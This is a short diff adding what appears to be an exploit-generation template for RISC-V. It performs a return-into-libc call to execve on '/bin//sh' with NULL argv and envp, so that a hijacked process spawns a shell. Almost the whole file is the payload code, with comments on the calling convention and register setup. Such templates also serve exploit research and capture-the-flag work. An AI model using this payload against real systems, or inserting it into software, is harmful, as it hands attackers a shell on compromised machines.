@@ -1,0 +1,24 @@
+; execve("/bin//sh", NULL, NULL) via a call into libc's execve()
+;
+;   int execve(const char *pathname, char *const argv[], char *const envp[]);
+;
+; Return-into-libc: glibc's execve is an ordinary C function (a thin wrapper
+; around the execve syscall, RV64 #221 / 0xdd), so we follow the RISC-V calling
+; convention -- arg1=a0, arg2=a1, arg3=a2 -- then jump to it.
+; argv=NULL and envp=NULL is the minimal invocation; Linux still accepts a NULL
+; argv (deprecated), so the new image gets no args/env. For a normal shell,
+; point a1 at an in-memory {&path, NULL} array instead.
+; execve returns only on error, so a plain `jr` (jalr zero, 0(reg)) is enough.
+
+; execve(path, NULL, NULL)
+lc(REG1)
+mov(a0, REG1)    ; a0 <- &buf      path
+free(REG1)
+lc(REG1)
+mov(a1, REG1)    ; a1 <- 0         argv = NULL
+free(REG1)
+lc(REG1)
+mov(a2, REG1)    ; a2 <- 0         envp = NULL
+free(REG1)
+lc(REG1)         ; REG1 <- &execve   libc symbol address
+raw([jr], [REG1], [], [REG1, a0, a1, a2])      ; jr execve
